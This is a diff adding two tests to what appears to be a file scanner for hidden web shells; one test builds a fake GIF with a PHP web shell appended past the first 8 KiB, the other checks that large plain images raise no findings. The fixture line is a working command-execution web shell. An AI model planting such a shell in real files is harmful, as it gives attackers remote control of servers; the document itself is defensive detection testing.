@@ -307,6 +307,31 @@ def test_payload_in_css_and_svg_is_scanned(make_tree, ruleset: RuleSet) -> None:
     assert flagged == {"assets/theme.css", "assets/logo.svg"}
 
 
+def test_payload_appended_past_the_head_window_is_flagged(tmp_path, ruleset: RuleSet) -> None:
+    """A shell appended to a real image sits past the first window.
+
+    Only the first 8 KiB of a media file used to be read, so a payload added
+    after the image data of an ordinary photo was invisible: the header is a
+    valid GIF, the extension is .gif, and the bytes that matter are at the end
+    of the file.
+    """
+    target = tmp_path / "assets" / "photo.gif"
+    target.parent.mkdir(parents=True)
+    target.write_bytes(b"GIF89a" + b"\x00" * 40000 + b"<?php system($_GET['c']); ?>")
+
+    result = scan(tmp_path, ruleset=ruleset, min_score=DEFAULT_THRESHOLD)
+    assert [finding.path for finding in result.findings] == ["assets/photo.gif"]
+
+
+def test_large_media_without_a_payload_stays_quiet(tmp_path, ruleset: RuleSet) -> None:
+    """Reading the tail must not turn ordinary image bytes into findings."""
+    target = tmp_path / "assets" / "photo.jpg"
+    target.parent.mkdir(parents=True)
+    target.write_bytes(b"\xff\xd8\xff\xe0" + bytes(range(256)) * 300)
+
+    assert scan(tmp_path, ruleset=ruleset, min_score=1).findings == []
+
+
 def test_diff_reports_only_new_or_worse() -> None:
     baseline = [
         Finding("known.php", 70, LEVEL_HIGH),
